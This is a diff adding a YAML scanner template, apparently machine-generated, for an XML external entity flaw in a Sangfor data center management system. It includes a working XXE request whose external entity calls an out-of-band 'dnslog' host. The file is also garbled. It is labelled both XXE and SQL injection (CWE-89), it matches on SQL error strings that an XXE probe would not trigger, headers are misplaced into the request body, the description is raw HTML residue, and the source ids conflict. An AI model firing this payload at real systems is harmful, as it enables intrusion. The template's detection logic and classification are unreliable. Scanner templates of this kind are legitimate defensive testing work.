@@ -1,0 +1,138 @@
+Id:
+VulnIde: 'vuln-Tss-4775'
+Name: '深信服数据中心管理系统 XML 实体注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/src/sangforindex'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, likeGecko)
+      Accept: 
+    PostData: |-
+      text/xml,application/xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Content-Type: text/xml
+      Accept-Encoding: gzip, deflate, br
+      Accept-Language: zh-CN,zh;q=0.9
+      Connection: Keep-alive
+      Content-Length: 135
+      <?xml version="1.0" encoding="utf-8" ?><!DOCTYPE root [
+      <!ENTITY rootas SYSTEM "http://dnslog">
+      ]>
+      <xxx>
+      &rootas;
+      </xxx>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】深信服数据中心管理系统 XML 实体注入漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3E深信服数据中心管理系统 XML 实体注入漏洞%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3EGET /src/sangforindex HTTP/1.1
+  Host: ip:port
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, likeGecko)
+  Accept:
+  text/xml,application/xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+  Content-Type: text/xml
+  Accept-Encoding: gzip, deflate, br
+  Accept-Language: zh-CN,zh;q=0.9
+  Connection: Keep-alive
+  Content-Length: 135
+  %3C?xml version="1.0" encoding="utf-8" ?%3E%3C!DOCTYPE root [
+  %3C!ENTITY rootas SYSTEM "http://dnslog"%3E
+  ]%3E
+  %3Cxxx%3E
+  &rootas;
+  %3C/xxx%3E%3C/pre%3E%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+   %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/\u6df1\u4fe1\u670d\u6570\u636e\u4e2d\u5fc3\u7ba1\u7406\u7cfb\u7edfXML\u5b9e\u4f53\u6ce8\u5165\u6f0f\u6d1e.txt" title="深信服数据中心管理系统 XML 实体注入漏洞.txt"%3E深信服数据中心管理系统 XML 实体注入漏洞.txt%3C/a%3E %3C/img%3E
+  %3C/p%3E
+  %3Cbr%3E%3Cbr%3E
+  GET /src/sangforindex HTTP/1.1
+  Host: ip:port
+  Upgrade-Insecure-Requests:
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-5696）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105696
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 深信服数据中心管理系统 XML 实体注入漏洞
+    Description: |
+      【语料描述】深信服数据中心管理系统 XML 实体注入漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3E深信服数据中心管理系统 XML 实体注入漏洞%3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3EGET /src/sangforindex HTTP/1.1
+      Host: ip:port
+      Upgrade-Insecure-Requests: 1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, likeGecko)
+      Accept:
+      text/xml,application/xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Content-Type: text/xml
+      Accept-Encoding: gzip, deflate, br
+      Accept-Language: zh-CN,zh;q=0.9
+      Connection: Keep-alive
+      Content-Length: 135
+      %3C?xml version="1.0" encoding="utf-8" ?%3E%3C!DOCTYPE root [
+      %3C!ENTITY rootas SYSTEM "http://dnslog"%3E
+      ]%3E
+      %3Cxxx%3E
+      &rootas;
+      %3C/xxx%3E%3C/pre%3E%3Cbr%3E%3Cbr%3E%3Cp style="line-height: 20px;"%3E
+       %3Cimg style="vertical-align: middle; margin-right: 20px;" src="/css/img/unknown.png"/%3E%3Ca style="font-size:20px; color:#0066cc;" href="/file/file/2024/20240516/\u6df1\u4fe1\u670d\u6570\u636e\u4e2d\u5fc3\u7ba1\u7406\u7cfb\u7edfXML\u5b9e\u4f53\u6ce8\u5165\u6f0f\u6d1e.txt" title="深信服数据中心管理系统 XML 实体注入漏洞.txt"%3E深信服数据中心管理系统 XML 实体注入漏洞.txt%3C/a%3E %3C/img%3E
+      %3C/p%3E
+      %3Cbr%3E%3Cbr%3E
+      GET /src/sangforindex HTTP/1.1
+      Host: ip:port
+      Upgrade-Insecure-Requests:
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-5696）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-5696)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-5696). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
